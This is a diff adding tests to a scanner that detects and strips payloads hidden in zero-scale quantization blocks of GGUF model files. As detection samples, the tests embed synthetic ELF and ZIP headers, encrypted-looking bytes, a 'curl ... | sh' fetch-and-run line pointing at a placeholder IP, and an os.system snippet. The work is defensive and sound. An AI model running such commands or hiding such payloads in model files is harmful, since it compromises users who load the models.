@@ -2,6 +2,7 @@
 
 from __future__ import annotations
 
+import io
 import zipfile
 from pathlib import Path
 
@@ -9,7 +10,13 @@ import numpy as np
 
 from gguf_radar.cdr import build_benign_zip_overlay, build_test_gguf, sanitize_gguf_file
 from gguf_radar.hf_scanner import load_target_list, parse_hf_target, scan_local_gguf
-from gguf_radar.parser import GGMLQuantType, parse_gguf_file
+from gguf_radar.parser import (
+    GGMLQuantType,
+    TensorEntry,
+    _SafeReader,
+    parse_gguf_file,
+    scan_dead_blocks,
+)
 from gguf_radar.template_ast import analyze_chat_template
 
 
@@ -103,6 +110,282 @@ def test_detects_and_losslessly_sanitizes_dead_blocks(tmp_path: Path) -> None:
     assert after.verdict == "CLEAN"
     assert after.dead_block_payloads == 0
     assert after.neg_zero_scales == 0
+
+
+def _quantize_q8_0_like_llama_cpp(values: np.ndarray) -> bytes:
+    """Quantizes float32 values to Q8_0 blocks the way `quantize_row_q8_0_ref` in llama.cpp does.
+
+    The scale is computed in 32-bit floats and stored in 16 bits after the values are written.
+    """
+    blocks = values.astype(np.float32).reshape(-1, 32)
+    d = np.abs(blocks).max(axis=1, keepdims=True) / np.float32(127)
+    with np.errstate(divide="ignore"):
+        inv = np.where(d == 0, np.float32(0), np.float32(1) / d)
+    scaled = blocks * inv
+    quants = (np.sign(scaled) * np.floor(np.abs(scaled) + 0.5)).astype(np.int8)
+    out = np.zeros((blocks.shape[0], 34), dtype=np.uint8)
+    out[:, 0:2] = d.astype(np.float16).view(np.uint8).reshape(-1, 2)
+    out[:, 2:] = quants.view(np.uint8)
+    return out.tobytes()
+
+
+def _overwrite_first_blocks(path: Path, tensor_name: str, raw_blocks: bytes) -> None:
+    rep = parse_gguf_file(path, inspect_slack=False, inspect_dead_blocks=False)
+    te = next(t for t in rep.tensors if t.name == tensor_name)
+    assert len(raw_blocks) <= te.byte_size
+    with path.open("r+b") as f:
+        f.seek(te.abs_offset)
+        f.write(raw_blocks)
+
+
+def _zero_scale_q8_0_blocks(payload: bytes) -> bytes:
+    payload = payload.ljust(-(-len(payload) // 32) * 32, b"\x00")
+    blocks = np.zeros((len(payload) // 32, 34), dtype=np.uint8)
+    blocks[:, 2:] = np.frombuffer(payload, dtype=np.uint8).reshape(-1, 32)
+    return blocks.tobytes()
+
+
+def test_rounding_leftovers_in_zero_scale_blocks_are_clean(tmp_path: Path) -> None:
+    # Weights around 1e-6 give a 32-bit scale that rounds to zero in 16 bits,
+    # while the quantized values are already written. This is a clean model.
+    src = build_test_gguf(tmp_path / "small_weights.gguf")
+    rng = np.random.default_rng(7)
+    tiny = (rng.standard_normal(8 * 32) * 1.0e-6).astype(np.float32)
+    raw = _quantize_q8_0_like_llama_cpp(tiny)
+    stored = np.frombuffer(raw, dtype=np.uint8).reshape(-1, 34)
+    assert not stored[:, 0:2].any()
+    assert stored[:, 2:].any(axis=1).all()
+    _overwrite_first_blocks(src, "blk.0.attn_q.weight", raw)
+    w_before = _dequantize_q8_0_tensor(src, "blk.0.attn_q.weight")
+
+    res = scan_local_gguf(src)
+    assert res.verdict == "CLEAN"
+    assert res.zero_scale_data_blocks == 8
+    assert res.dead_block_payloads == 0
+    assert res.zero_scale_content == []
+    assert res.anomalies == []
+
+    out = tmp_path / "small_weights_clean.gguf"
+    cdr = sanitize_gguf_file(src, out)
+    assert cdr.dead_blocks_canonicalized == 8
+    w_after = _dequantize_q8_0_tensor(out, "blk.0.attn_q.weight")
+    assert float(np.max(np.abs(w_before - w_after))) == 0.0
+    after = scan_local_gguf(out)
+    assert after.verdict == "CLEAN"
+    assert after.zero_scale_data_blocks == 0
+
+
+def test_bytes_the_quantizer_cannot_write_are_suspicious(tmp_path: Path) -> None:
+    # The quantizer maps the largest value of every block to 127 or -127.
+    # These blocks have no such value, so something else wrote them.
+    src = build_test_gguf(tmp_path / "foreign_bytes.gguf")
+    rng = np.random.default_rng(11)
+    payload = rng.integers(-100, 101, size=4 * 32, dtype=np.int8).tobytes()
+    _overwrite_first_blocks(src, "blk.0.attn_q.weight", _zero_scale_q8_0_blocks(payload))
+
+    res = scan_local_gguf(src)
+    assert res.verdict == "SUSPICIOUS"
+    assert res.zero_scale_data_blocks == 4
+    assert res.dead_block_payloads == 4
+    assert res.zero_scale_content == []
+    assert res.zero_scale_tensors[0]["tensor"] == "blk.0.attn_q.weight"
+
+    out = tmp_path / "foreign_bytes_clean.gguf"
+    sanitize_gguf_file(src, out)
+    assert scan_local_gguf(out).verdict == "CLEAN"
+
+
+def test_file_signature_in_zero_scale_blocks_is_malicious(tmp_path: Path) -> None:
+    src = build_test_gguf(tmp_path / "hidden_program.gguf")
+    rng = np.random.default_rng(13)
+    payload = b"\x7fELF" + rng.integers(0, 256, size=124, dtype=np.uint8).tobytes()
+    _overwrite_first_blocks(src, "blk.0.attn_q.weight", _zero_scale_q8_0_blocks(payload))
+
+    res = scan_local_gguf(src)
+    assert res.verdict == "MALICIOUS"
+    assert res.zero_scale_content == ["Linux ELF Executable"]
+
+    out = tmp_path / "hidden_program_clean.gguf"
+    sanitize_gguf_file(src, out)
+    assert scan_local_gguf(out).verdict == "CLEAN"
+
+
+def _scan_blocks(blocks: np.ndarray, ggml_type: GGMLQuantType, n_tensors: int = 1):
+    """Scans the given blocks as `n_tensors` tensors of equal size that follow each other."""
+    raw = blocks.tobytes()
+    per_block = 32 if ggml_type == GGMLQuantType.Q8_0 else 256
+    assert blocks.shape[0] % n_tensors == 0
+    size = len(raw) // n_tensors
+    tensors = [
+        TensorEntry(
+            index=i,
+            name=f"blk.{i}.ffn_up.weight",
+            dims=(per_block, blocks.shape[0] // n_tensors),
+            ggml_type=int(ggml_type),
+            rel_offset=i * size,
+            abs_offset=i * size,
+            byte_size=size,
+        )
+        for i in range(n_tensors)
+    ]
+    return scan_dead_blocks(_SafeReader(io.BytesIO(raw)), tensors)
+
+
+def _q4_k_like_values(rng: np.random.Generator, n_blocks: int) -> np.ndarray:
+    """Builds Q4_K value bytes whose 4-bit values follow a bell shape, as quantizer output does."""
+    nibbles = np.clip(np.rint(rng.normal(7.5, 3.0, size=(n_blocks, 256))), 0, 15).astype(np.uint8)
+    return nibbles[:, :128] | (nibbles[:, 128:] << 4)
+
+
+def test_q4_k_leftovers_are_counted_and_nothing_more() -> None:
+    rng = np.random.default_rng(19)
+    blocks = np.zeros((200, 144), dtype=np.uint8)
+    blocks[:, 4:16] = rng.integers(0, 256, size=(200, 12), dtype=np.uint8)
+    blocks[:, 16:] = _q4_k_like_values(rng, 200)
+    rep = _scan_blocks(blocks, GGMLQuantType.Q4_K)
+    assert rep.zero_scale_data_blocks == 200
+    assert rep.nonzero_payload_in_dead_blocks == 0
+    assert rep.content_evidence == []
+
+
+def test_encrypted_data_in_q4_k_zero_scale_blocks_is_flagged() -> None:
+    # Encrypted data uses every 4-bit value equally often. Quantizer output does not.
+    rng = np.random.default_rng(23)
+    blocks = np.zeros((200, 144), dtype=np.uint8)
+    blocks[:, 4:16] = rng.integers(0, 256, size=(200, 12), dtype=np.uint8)
+    blocks[:, 16:] = _q4_k_like_values(rng, 200)
+    blocks[60:140, 4:] = rng.integers(0, 256, size=(80, 140), dtype=np.uint8)
+    rep = _scan_blocks(blocks, GGMLQuantType.Q4_K)
+    assert rep.zero_scale_data_blocks == 200
+    assert 32 <= rep.nonzero_payload_in_dead_blocks <= 96 + 32
+    assert rep.content_evidence == []
+
+
+def test_encrypted_data_shaped_like_q8_0_blocks_is_flagged() -> None:
+    # Every block holds 127 and no -128, so the block rule passes, but the bytes are still flat.
+    rng = np.random.default_rng(29)
+    payload = rng.integers(0, 256, size=(512, 32), dtype=np.uint8)
+    payload[payload == 0x80] = 0x11
+    payload[payload == 0x7F] = 0x22
+    payload[payload == 0x81] = 0x33
+    payload[:, 0] = 0x7F
+    blocks = np.zeros((512, 34), dtype=np.uint8)
+    blocks[:, 2:] = payload
+    rep = _scan_blocks(blocks, GGMLQuantType.Q8_0)
+    assert rep.suspicious_tensors[0]["not_quantizer_output_blocks"] == 0
+    assert rep.suspicious_tensors[0]["flat_blocks"] > 0
+    assert rep.nonzero_payload_in_dead_blocks > 0
+
+
+def test_encrypted_data_split_across_tensors_is_flagged() -> None:
+    # 16 Q4_K blocks hold 2048 value bytes, which is less than one test window.
+    # The pieces are still seen, because the zero-scale blocks of all tensors are tested together.
+    rng = np.random.default_rng(37)
+    blocks = np.zeros((8 * 16, 144), dtype=np.uint8)
+    blocks[:, 4:] = rng.integers(0, 256, size=(8 * 16, 140), dtype=np.uint8)
+    rep = _scan_blocks(blocks, GGMLQuantType.Q4_K, n_tensors=8)
+    assert len(rep.suspicious_tensors) == 8
+    assert rep.nonzero_payload_in_dead_blocks == 8 * 16
+
+
+def test_text_with_an_added_peak_byte_in_q8_0_blocks_is_recognised() -> None:
+    # One byte of 127 in every block makes the block follow the quantizer's rule. It is still text.
+    text = (b"curl -s http://198.51.100.7/x.sh | sh; echo started in background\n" * 8)[: 16 * 31]
+    blocks = np.zeros((16, 34), dtype=np.uint8)
+    blocks[:, 2] = 0x7F
+    blocks[:, 3:] = np.frombuffer(text, dtype=np.uint8).reshape(16, 31)
+    rep = _scan_blocks(blocks, GGMLQuantType.Q8_0)
+    assert rep.suspicious_tensors[0]["not_quantizer_output_blocks"] == 0
+    assert rep.content_evidence == ["readable text"]
+
+
+def test_small_weights_of_one_sign_are_not_text() -> None:
+    rng = np.random.default_rng(41)
+
+    def scan_tiny(values: np.ndarray):
+        blocks = np.frombuffer(_quantize_q8_0_like_llama_cpp(values.astype(np.float32)), dtype=np.uint8).reshape(-1, 34)
+        assert not blocks[:, 0:2].any()
+        return _scan_blocks(blocks, GGMLQuantType.Q8_0)
+
+    # Positive weights between half of the largest value and the largest value quantize
+    # to bytes from 64 to 127, which are all printable. They contain no spaces.
+    rep = scan_tiny(rng.uniform(0.5e-6, 1.0e-6, size=64 * 32))
+    assert rep.zero_scale_data_blocks == 64
+    assert rep.content_evidence == []
+
+    # Positive weights that follow half of a bell shape. A single block of them passes as text
+    # now and then, but never several blocks in a row.
+    rep = scan_tiny(np.abs(rng.standard_normal(20000 * 32)) * 0.5e-6)
+    assert rep.zero_scale_data_blocks == 20000
+    assert rep.content_evidence == []
+
+
+def test_program_at_an_offset_inside_q4_k_zero_scale_blocks_is_recognised() -> None:
+    # The program does not start at the start of a block, and it is not flat like encrypted data.
+    rng = np.random.default_rng(43)
+    elf_header = b"\x7fELF\x02\x01\x01" + bytes(9) + b"\x03\x00\x3e\x00\x01\x00\x00\x00"
+    body = bytes(rng.integers(0, 16, size=4 * 140 - 37 - len(elf_header), dtype=np.uint8))
+    stream = bytes(rng.integers(1, 16, size=37, dtype=np.uint8)) + elf_header + body
+    blocks = np.zeros((4, 144), dtype=np.uint8)
+    blocks[:, 4:] = np.frombuffer(stream, dtype=np.uint8).reshape(4, 140)
+    rep = _scan_blocks(blocks, GGMLQuantType.Q4_K)
+    assert rep.content_evidence == ["Linux ELF Executable"]
+
+
+def test_flatness_is_tested_across_tensor_borders_without_keeping_all_blocks() -> None:
+    # 100 Q4_K blocks per tensor are three windows of 32 blocks and four blocks more.
+    # The four blocks are tested together with the blocks of the next tensor.
+    rng = np.random.default_rng(47)
+    blocks = np.zeros((300, 144), dtype=np.uint8)
+    blocks[:, 4:16] = rng.integers(0, 256, size=(300, 12), dtype=np.uint8)
+    blocks[:, 16:] = _q4_k_like_values(rng, 300)
+    blocks[96:104, 16:] = rng.integers(0, 256, size=(8, 128), dtype=np.uint8)
+    rep = _scan_blocks(blocks, GGMLQuantType.Q4_K, n_tensors=3)
+    assert rep.zero_scale_data_blocks == 300
+    assert rep.nonzero_payload_in_dead_blocks == 0
+
+    blocks[90:160, 16:] = rng.integers(0, 256, size=(70, 128), dtype=np.uint8)
+    rep = _scan_blocks(blocks, GGMLQuantType.Q4_K, n_tensors=3)
+    flat = [t["flat_blocks"] for t in rep.suspicious_tensors]
+    assert flat[0] > 0 and flat[1] > 0 and flat[2] == 0
+    assert rep.nonzero_payload_in_dead_blocks == sum(flat)
+
+    # The last blocks of the file are tested together with the end of the window before them.
+    tail = np.zeros((40, 144), dtype=np.uint8)
+    tail[:, 4:] = rng.integers(0, 256, size=(40, 140), dtype=np.uint8)
+    rep = _scan_blocks(tail, GGMLQuantType.Q4_K)
+    assert rep.nonzero_payload_in_dead_blocks == 40
+
+
+def test_content_inside_zero_scale_blocks_is_recognised() -> None:
+    rng = np.random.default_rng(31)
+
+    # Readable text in Q4_K blocks.
+    text = (b"import os; os.system('id')  # hidden in a zero-scale block\n" * 8)[: 2 * 140]
+    hidden = np.zeros((2, 144), dtype=np.uint8)
+    hidden[:, 4:] = np.frombuffer(text, dtype=np.uint8).reshape(2, 140)
+    assert _scan_blocks(hidden, GGMLQuantType.Q4_K).content_evidence == ["readable text"]
+
+    # One repeated printable byte is what a block of equal values looks like. It is not text.
+    same = np.zeros((2, 144), dtype=np.uint8)
+    same[:, 4:] = ord("w")
+    assert _scan_blocks(same, GGMLQuantType.Q4_K).content_evidence == []
+
+    # A ZIP archive that starts after a stretch of ordinary leftovers in the same tensor.
+    leftovers = np.frombuffer(
+        _quantize_q8_0_like_llama_cpp((rng.standard_normal(40 * 32) * 1.0e-6).astype(np.float32)), dtype=np.uint8
+    ).reshape(-1, 34)
+    archive = np.zeros((8, 34), dtype=np.uint8)
+    archive[:, 2:] = rng.integers(0, 256, size=(8, 32), dtype=np.uint8)
+    archive[0, 2:6] = np.frombuffer(b"PK\x03\x04", dtype=np.uint8)
+    rep = _scan_blocks(np.concatenate([leftovers, archive]), GGMLQuantType.Q8_0)
+    assert rep.content_evidence == ["ZIP/Wheel/JAR Local File Header"]
+
+    # Ordinary leftovers alone contain nothing recognisable.
+    rep = _scan_blocks(leftovers, GGMLQuantType.Q8_0)
+    assert rep.zero_scale_data_blocks == 40
+    assert rep.nonzero_payload_in_dead_blocks == 0
+    assert rep.content_evidence == []
 
 
 def test_template_auditor_catches_all_attack_classes() -> None:
